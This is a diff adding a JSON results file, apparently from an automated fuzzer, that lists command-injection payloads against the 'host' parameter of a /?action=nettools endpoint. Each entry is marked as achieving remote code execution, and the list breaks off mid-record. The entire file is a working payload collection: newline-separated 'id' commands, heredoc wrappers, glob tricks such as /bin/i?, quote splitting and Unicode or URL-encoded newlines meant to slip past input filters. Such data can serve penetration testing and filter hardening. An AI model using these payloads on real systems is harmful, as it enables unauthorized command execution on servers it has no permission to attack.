@@ -1,0 +1,1304 @@
+[
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "\nid",
+    "generation": 0,
+    "discovery_time": 1775320205.3889248
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 0,
+    "discovery_time": 1775320205.422494
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "\nid",
+    "generation": 0,
+    "discovery_time": 1775320205.698112
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 0,
+    "discovery_time": 1775320205.728245
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "\nid",
+    "generation": 0,
+    "discovery_time": 1775320205.986565
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 0,
+    "discovery_time": 1775320206.014111
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "\nid",
+    "generation": 0,
+    "discovery_time": 1775320206.3089228
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 0,
+    "discovery_time": 1775320206.337708
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "\nid",
+    "generation": 0,
+    "discovery_time": 1775320206.630616
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 0,
+    "discovery_time": 1775320206.6585422
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "\nid",
+    "generation": 0,
+    "discovery_time": 1775320206.895488
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 0,
+    "discovery_time": 1775320206.921684
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "\nid",
+    "generation": 0,
+    "discovery_time": 1775320207.220001
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 0,
+    "discovery_time": 1775320207.250169
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.460139
+  },
+  {
+    "payload": "sh<<EOF\n\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.488191
+  },
+  {
+    "payload": "12\\\n7.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.58931
+  },
+  {
+    "payload": "\n127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.693805
+  },
+  {
+    "payload": "127.0.0.1\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.72233
+  },
+  {
+    "payload": "\ni\"\"d",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.750527
+  },
+  {
+    "payload": "\n''id",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.778513
+  },
+  {
+    "payload": "127.0.0.%001\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "null_byte"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.808055
+  },
+  {
+    "payload": "sh<<EOF\n127.0.0.1\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.84051
+  },
+  {
+    "payload": "\ni''d",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.870733
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.9036548
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 1,
+    "discovery_time": 1775320207.936485
+  },
+  {
+    "payload": "\ni\\\nd",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.0118961
+  },
+  {
+    "payload": "\r\n\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.0418198
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.071135
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.097453
+  },
+  {
+    "payload": "\r\n\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.164829
+  },
+  {
+    "payload": "127.0.0.1\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.1897368
+  },
+  {
+    "payload": "12\"\"7.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.215925
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.241337
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.2652748
+  },
+  {
+    "payload": "%e5%98%8a%e5%98%8d127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.290988
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.315215
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.34026
+  },
+  {
+    "payload": "\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.367242
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.4309871
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.460992
+  },
+  {
+    "payload": "sh<<EOF\n\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775320208.4962509
+  },
+  {
+    "payload": "\ni\"\"d",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "\nid",
+    "generation": 3,
+    "discovery_time": 1775320208.788477
+  },
+  {
+    "payload": "sh<<EOF\n\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "\nid",
+    "generation": 3,
+    "discovery_time": 1775320208.946603
+  },
+  {
+    "payload": "\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "\nid",
+    "generation": 3,
+    "discovery_time": 1775320208.977607
+  },
+  {
+    "payload": "127.0.0.1\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 3,
+    "discovery_time": 1775320209.0097091
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 3,
+    "discovery_time": 1775320209.040213
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "\nid",
+    "generation": 3,
+    "discovery_time": 1775320209.073079
+  },
+  {
+    "payload": "\n\"\"id",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "\nid",
+    "generation": 3,
+    "discovery_time": 1775320209.10592
+  },
+  {
+    "payload": "sh<<EOF\n127.0.0.1\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 3,
+    "discovery_time": 1775320209.141825
+  },
+  {
+    "payload": "\r\n127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 3,
+    "discovery_time": 1775320209.1748538
+  },
+  {
+    "payload": "%0a\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "\nid",
+    "generation": 3,
+    "discovery_time": 1775320209.202656
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 3,
+    "discovery_time": 1775320209.304544
+  },
+  {
+    "payload": "sh<<EOF\n\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.334899
+  },
+  {
+    "payload": "\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.365205
+  },
+  {
+    "payload": "127.0.0.1\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.40541
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.4331641
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.4649332
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.4966772
+  },
+  {
+    "payload": "/b[i]n/id",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.529408
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.559551
+  },
+  {
+    "payload": "sh<<EOF\n127.0.0.1\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.687816
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "case_swap"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.7185202
+  },
+  {
+    "payload": "\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.7512808
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.82747
+  },
+  {
+    "payload": "127\uff0e0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.8622248
+  },
+  {
+    "payload": "127.0.0.1\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320209.989602
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775320210.019766
+  },
+  {
+    "payload": "%0d%0a127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 5,
+    "discovery_time": 1775320213.97031
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 5,
+    "discovery_time": 1775320213.9967391
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.06778
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.0977979
+  },
+  {
+    "payload": "sh<<EOF\n127.0.0.1\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.131721
+  },
+  {
+    "payload": "\n\"\"id",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.165049
+  },
+  {
+    "payload": "127.0.0.1\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.2373362
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.317697
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.346575
+  },
+  {
+    "payload": "\n127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.378007
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.4109938
+  },
+  {
+    "payload": "sh<<EOF\n\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.443699
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.474148
+  },
+  {
+    "payload": "127.0.0.1\n/bin/i?",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 5,
+    "discovery_time": 1775320214.556588
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "\nid",
+    "generation": 6,
+    "discovery_time": 1775320214.639297
+  },
+  {
+    "payload": "/b[i]n/id",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 6,
+    "discovery_time": 1775320214.667906
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 6,
+    "discovery_time": 1775320214.6990469
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 6,
+    "discovery_time": 1775320214.825772
+  },
+  {
+    "payload": "sh<<EOF\n127.0.0.1\nid\nEOF",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 6,
+    "discovery_time": 1775320214.856713
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "\nid",
+    "generation": 6,
+    "discovery_time": 1775320214.88723
+  },
+  {
+    "payload": "\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "\nid",
+    "generation": 6,
+    "discovery_time": 1775320214.919938
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/?action=nettools",
+    "param": "host",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
